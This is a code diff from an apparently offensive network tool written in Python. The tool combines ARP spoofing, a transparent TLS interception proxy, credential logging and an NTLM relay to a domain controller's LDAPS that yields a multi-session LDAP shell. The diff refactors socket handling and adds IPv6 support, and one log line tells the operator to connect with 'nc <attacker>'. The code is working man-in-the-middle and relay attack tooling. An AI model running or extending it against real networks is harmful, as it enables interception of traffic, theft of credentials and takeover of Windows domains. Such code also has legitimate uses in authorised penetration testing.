@@ -11,7 +11,6 @@ import os
 import re
 import socket
 import ssl
-import struct
 import threading
 from datetime import datetime
 from urllib.parse import parse_qs, unquote_plus
@@ -19,13 +18,13 @@ from urllib.parse import parse_qs, unquote_plus
 from .. import certreq
 from ..certs import CertStore, enable_keylog, upstream_context
 from ..logging_utils import cred, log
-from ..net import ARPSpoofer, NetRedirect, Shutdown, exclude_targets, expand_targets
+from ..net import (ARPSpoofer, NetRedirect, Shutdown, exclude_targets, expand_targets,
+                   is_ipv6, listen_socket, original_dst)
 # Internal NTLM relay -> DC LDAPS: we reuse AS IS the BER/SPNEGO and the
 # multi-session shell already written for the ldaps mode (no impacket, all handmade).
 from .ldaps import (REG, LdapShell, _ber_int, _try_frame, _tlv, ldap_msg_info,
                     ntlm_message, _probe_whoami)
 
-SO_ORIGINAL_DST = 80  # <linux/netfilter_ipv4.h>
 
 # SPNEGO OID 1.3.6.1.5.5.2 and NTLM OID 1.3.6.1.4.1.311.2.2.10 (BER-encoded, ready to paste).
 _SPNEGO_OID = bytes([0x06, 0x06, 0x2B, 0x06, 0x01, 0x05, 0x05, 0x02])
@@ -237,8 +236,7 @@ class ProxyConn(threading.Thread):
         self._ldap_buf = b""      # leftover LDAP framing between Type1 and Type3
 
     def _orig_dst(self):
-        data = self.client.getsockopt(socket.SOL_IP, SO_ORIGINAL_DST, 16)
-        return socket.inet_ntoa(data[4:8]), struct.unpack("!H", data[2:4])[0]
+        return original_dst(self.client)
 
     def _passthrough(self, peer, ip, port, sni):
         """Transparent TCP relay: we do NOT terminate TLS (stays end-to-end).
@@ -672,15 +670,12 @@ def run(args):
         log.info("[SHELL] internal NTLM->LDAPS relay to DC %s -> multi-session LDAP shell "
                  "(connect: nc <attacker> %d)", dc, args.ldap_shell)
 
-    srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-    srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-    srv.bind(("0.0.0.0", args.proxy_port))
-    srv.listen(100)
-    log.info("[*] TLS proxy listening on :%d", args.proxy_port)
+    srv = listen_socket(args.listen_addr, args.proxy_port)
+    log.info("[*] TLS proxy listening on [%s]:%d", args.listen_addr, args.proxy_port)
 
     only_ips = ([i.strip() for i in args.only_ips.split(",") if i.strip()]
                 if args.only_ips else None)
-    redirect = NetRedirect(ports, args.proxy_port, only_ips)
+    redirect = NetRedirect(ports, args.proxy_port, only_ips, ipv6=is_ipv6(args.listen_addr))
     shutdown = Shutdown()
     spoofer = None
 
@@ -696,7 +691,7 @@ def run(args):
     shutdown.register(redirect.disable)
     if not args.no_arp:
         spoofer = ARPSpoofer(targets, args.gateway, args.interface,
-                             extra_peers=only_ips)
+                             extra_peers=[i for i in only_ips or [] if not is_ipv6(i)])
         spoofer.start()
         shutdown.register(spoofer.stop)
 
